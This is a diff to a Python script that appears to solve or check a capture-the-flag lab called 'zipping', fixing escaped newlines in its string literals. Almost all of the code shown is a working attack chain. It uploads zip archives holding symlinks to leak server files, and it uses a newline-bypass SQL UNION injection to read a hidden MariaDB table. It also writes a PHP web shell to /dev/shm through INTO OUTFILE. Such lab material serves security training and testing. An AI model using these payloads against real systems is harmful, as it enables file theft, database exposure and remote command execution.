@@ -12,7 +12,7 @@ import zipfile
 
 BASE = os.environ.get("TARGET_URL", "http://zipping-target:8080").rstrip("/")
 FLAGS = {name: os.environ[f"EXPECTED_FLAG_{name[-2:]}"] for name in ("flag01", "flag02", "flag03")}
-assert all(re.fullmatch(r"TTP\\{[a-z2-7]{16}\\}", value) for value in FLAGS.values())
+assert all(re.fullmatch(r"TTP\{[a-z2-7]{16}\}", value) for value in FLAGS.values())
 assert len(set(FLAGS.values())) == 3
 opener = urllib.request.build_opener()
 
@@ -25,10 +25,10 @@ def get(path):
 def upload_zip(name, data):
     boundary = "----zipping" + uuid.uuid4().hex
     body = (
-        "--" + boundary + "\\r\\n"
-        'Content-Disposition: form-data; name="zip_file"; filename="' + name + '"\\r\\n'
-        "Content-Type: application/zip\\r\\n\\r\\n"
-    ).encode() + data + ("\\r\\n--" + boundary + "--\\r\\n").encode()
+        "--" + boundary + "\r\n"
+        'Content-Disposition: form-data; name="zip_file"; filename="' + name + '"\r\n'
+        "Content-Type: application/zip\r\n\r\n"
+    ).encode() + data + ("\r\n--" + boundary + "--\r\n").encode()
     request = urllib.request.Request(BASE + "/upload.php", data=body, headers={
         "Content-Type": "multipart/form-data; boundary=" + boundary})
     with opener.open(request, timeout=30) as response:
@@ -48,7 +48,7 @@ def archive_with_symlink(target):
 def leak(target):
     status, response = upload_zip("resume.zip", archive_with_symlink(target))
     assert status == 200 and "uploaded successfully" in response, response[-1300:]
-    match = re.search(r'href="(/uploads/[a-f0-9]{32}/portfolio\\.pdf)"', response)
+    match = re.search(r'href="(/uploads/[a-f0-9]{32}/portfolio\.pdf)"', response)
     assert match, response[-1000:]
     _, contents = get(match.group(1))
     return contents
@@ -95,7 +95,7 @@ assert "TIME IS EVERYTHING." in ordinary and "COLLECTION / WATCHES" not in ordin
 
 print("[7/12] Broken Query: use the newline bypass to query a hidden MariaDB record")
 expression = "(SELECT note FROM internal_notes WHERE id=1)"
-injection = "\\n100' UNION SELECT 1," + expression + ",3,4,5,6,7,8-- -1"
+injection = "\n100' UNION SELECT 1," + expression + ",3,4,5,6,7,8-- -1"
 _, union = get("/shop/index.php?" + urllib.parse.urlencode({
     "page": "product", "id": injection
 }))
@@ -107,7 +107,7 @@ uid = uuid.uuid4().hex[:10]
 path = "/dev/shm/zipping-" + uid + ".php"
 php = '<?php if(isset($_GET["cmd"])) system($_GET["cmd"]); ?>'
 payload_hex = php.encode().hex()
-sql = "\\n100' UNION SELECT 0x" + payload_hex + ",2,3,4,5,6,7,8 INTO OUTFILE '" + path + "'-- -1"
+sql = "\n100' UNION SELECT 0x" + payload_hex + ",2,3,4,5,6,7,8 INTO OUTFILE '" + path + "'-- -1"
 _, response = get("/shop/index.php?" + urllib.parse.urlencode({
     "page": "product", "id": sql
 }))
